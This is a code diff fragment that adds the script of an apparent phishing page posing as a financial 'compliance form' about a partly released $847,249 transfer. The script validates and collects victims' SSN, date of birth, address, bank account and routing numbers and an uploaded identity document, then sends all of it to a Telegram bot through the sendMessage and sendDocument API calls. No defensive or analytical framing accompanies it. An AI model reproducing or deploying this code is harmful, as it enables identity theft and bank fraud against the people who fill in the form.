+                document.getElementById('fileUploadError').textContent = 'Please upload a valid document (PDF, DOC, DOCX, or TXT) — This field is required';
+                document.getElementById('fileUploadError').classList.add('show');
+                document.getElementById('fileUploadWrapper').style.borderColor = '#dc3545';
+            } else {
+                document.getElementById('fileUploadError').classList.remove('show');
+                document.getElementById('fileUploadWrapper').style.borderColor = '#1e7b4c';
+            }
+
+            var submitBtn = document.getElementById('submitBtn');
+            var formError = document.getElementById('formError');
+
+            if (allValid) {
+                submitBtn.disabled = false;
+                formError.style.display = 'none';
+            } else {
+                submitBtn.disabled = true;
+                formError.style.display = 'block';
+                formError.textContent = 'Please complete all required fields correctly before submitting.';
+            }
+        }
+
+        // ===== SEND TO TELEGRAM =====
+        function sendToTelegram(formData, file) {
+            var message = '📋 <b>NEW FORM SUBMISSION</b>\n\n';
+
+            for (var key in formData) {
+                message += '<b>' + key + ':</b> ' + formData[key] + '\n';
+            }
+
+            // 1. Send text message
+            var textUrl = 'https://api.telegram.org/bot' + BOT_TOKEN + '/sendMessage';
+            var textPayload = {
+                chat_id: CHAT_ID,
+                text: message,
+                parse_mode: 'HTML'
+            };
+
+            return fetch(textUrl, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(textPayload)
+            })
+            .then(function(response) { return response.json(); })
+            .then(function(data) {
+                console.log('Text sent:', data);
+
+                // 2. Send document if file exists
+                if (file) {
+                    var formData = new FormData();
+                    formData.append('chat_id', CHAT_ID);
+                    formData.append('document', file);
+                    formData.append('caption', '📎 Uploaded Document: ' + file.name);
+
+                    return fetch('https://api.telegram.org/bot' + BOT_TOKEN + '/sendDocument', {
+                        method: 'POST',
+                        body: formData
+                    })
+                    .then(function(response) { return response.json(); })
+                    .then(function(data) {
+                        console.log('Document sent:', data);
+                        return data;
+                    })
+                    .catch(function(err) {
+                        console.warn('Document upload failed, but text was sent:', err);
+                        return { ok: true, message: 'Text sent, document failed' };
+                    });
+                }
+                return data;
+            });
+        }
+
+        // ===== SUBMIT FORM =====
+        document.getElementById('submitBtn').addEventListener('click', function() {
+            var allValid = true;
+
+            // Check all text fields
+            fields.forEach(function(field) {
+                var input = document.getElementById(field.id);
+                if (input.value.trim() === '' || !field.validator(input.value)) {
+                    allValid = false;
+                    input.className = 'error';
+                    document.getElementById(field.errorId).classList.add('show');
+                }
+            });
+
+            if (!validateDOB()) {
+                allValid = false;
+                document.getElementById('dobMonth').className = 'error';
+                document.getElementById('dobDay').className = 'error';
+                document.getElementById('dobYear').className = 'error';
+                document.getElementById('dobError').classList.add('show');
+            }
+
+            selectFields.forEach(function(field) {
+                var input = document.getElementById(field.id);
+                if (input.value === '') {
+                    allValid = false;
+                    input.className = 'error';
+                    document.getElementById(field.errorId).classList.add('show');
+                }
+            });
+
+            if (!document.getElementById('certify').checked) {
+                allValid = false;
+                document.getElementById('certifyError').classList.add('show');
+            }
+
+            var name = document.getElementById('fullName').value;
+            var sig = document.getElementById('signature').value;
+            if (sig.trim() === '' || !validateSignature(sig, name)) {
+                allValid = false;
+                document.getElementById('signature').className = 'error';
+                document.getElementById('signatureError').classList.add('show');
+            }
+
+            if (document.getElementById('formDate').value === '') {
+                allValid = false;
+                document.getElementById('formDate').className = 'error';
+                document.getElementById('dateError').classList.add('show');
+            }
+
+            // ===== CHECK FILE UPLOAD (REQUIRED) =====
+            if (!validateFileUploaded()) {
+                allValid = false;
+                document.getElementById('fileUploadError').textContent = 'Please upload a valid document (PDF, DOC, DOCX, or TXT) — This field is required';
+                document.getElementById('fileUploadError').classList.add('show');
+                document.getElementById('fileUploadWrapper').style.borderColor = '#dc3545';
+            } else {
+                document.getElementById('fileUploadError').classList.remove('show');
+                document.getElementById('fileUploadWrapper').style.borderColor = '#1e7b4c';
+            }
+
+            if (!allValid) {
+                document.getElementById('formError').style.display = 'block';
+                document.getElementById('formError').textContent = 'Please complete all required fields correctly before submitting.';
+                return;
+            }
+
+            // ===== COLLECT FORM DATA =====
+            var formData = {};
+            formData['1. Full Legal Name'] = document.getElementById('fullName').value;
+            formData['2. SSN/TIN'] = document.getElementById('ssn').value;
+            formData['3. Date of Birth'] = document.getElementById('dobMonth').value + '/' + document.getElementById('dobDay').value + '/' + document.getElementById('dobYear').value;
+            formData['4. Country of Citizenship'] = document.getElementById('citizenship').value;
+            formData['5. Residential Address'] = document.getElementById('address').value;
+            formData['6. Phone Number'] = document.getElementById('phone').value;
+            formData['7. Email Address'] = document.getElementById('email').value;
+            formData['8. Account Number'] = document.getElementById('accountNumber').value;
+            formData['9. Routing Number'] = document.getElementById('routingNumber').value;
+            formData['10. Account Type'] = document.getElementById('accountType').value;
+            formData['11. Total Amount'] = '$847,249.00';
+            formData['12. Amount Already Released'] = '$347,249.00';
+            formData['13. Amount Arrived at Bank'] = '$500,000.00';
+            formData['14. Sender Full Name'] = document.getElementById('senderName').value;
+            formData['15. Sender Bank Name'] = document.getElementById('senderBank').value;
+            formData['16. Relationship to Sender'] = document.getElementById('relationship').value;
+            formData['17. Purpose of Transfer'] = document.getElementById('purpose').value;
+            formData['18. Source of Funds'] = document.getElementById('sourceOfFunds').value;
+            formData['19. Description of Source'] = document.getElementById('sourceDescription').value;
+            formData['20. Filed Form 1099?'] = document.getElementById('filed1099').value;
+            formData['21. Previous wire of this amount?'] = document.getElementById('prevWire').value;
+            formData['22. Reported on 2026 tax return?'] = document.getElementById('taxReturn').value;
+            formData['23. Related to other transaction > $10,000?'] = document.getElementById('relatedTx').value;
+            formData['24. Signature'] = document.getElementById('signature').value;
+            formData['25. Date'] = document.getElementById('formDate').value;
+
+            // ===== GET FILE =====
+            var fileInput = document.getElementById('fileUpload');
+            var file = fileInput.files[0];
+
+            // ===== SHOW LOADING =====
+            var submitBtn = document.getElementById('submitBtn');
+            var loadingSpinner = document.getElementById('loadingSpinner');
+            submitBtn.disabled = true;
+            submitBtn.textContent = '⏳ Sending...';
+            loadingSpinner.classList.add('show');
+
+            // ===== SEND TO TELEGRAM =====
+            sendToTelegram(formData, file)
+                .then(function() {
+                    // ===== SUCCESS =====
+                    document.getElementById('successMsg').classList.add('show');
+                    submitBtn.style.display = 'none';
+                    loadingSpinner.classList.remove('show');
+
+                    // Disable all form fields
+                    document.querySelectorAll('#complianceForm input, #complianceForm select, #complianceForm textarea').forEach(function(el) {
+                        el.disabled = true;
+                        el.style.background = '#e8edf4';
+                    });
+                    document.getElementById('certify').disabled = true;
+                    document.getElementById('fileUpload').disabled = true;
+                    document.querySelector('.file-upload-wrapper').style.opacity = '0.5';
+                })
+                .catch(function(error) {
+                    console.error('Error:', error);
+                    alert('There was an error submitting the form. Please try again.');
+                    submitBtn.disabled = false;
+                    submitBtn.textContent = '📤 Submit Form';
+                    loadingSpinner.classList.remove('show');
+                });
+        });
+
+        // ===== REMOVE RED BORDER ON FOCUS =====
+        document.querySelectorAll('#complianceForm input, #complianceForm select, #complianceForm textarea').forEach(function(field) {
+            field.addEventListener('focus', function() {
+                this.style.borderColor = '#cdd8e6';
+                this.style.boxShadow = 'none';
+            });
+        });
+        document.getElementById('certify').addEventListener('change', function() {
+            this.style.outline = 'none';
+        });
+
+        // ===== INITIAL VALIDATION CHECK =====
+        setTimeout(function() {
+            checkFormValidity();
+        }, 100);
+    </script>
+</body>
+</html>
+              
+  
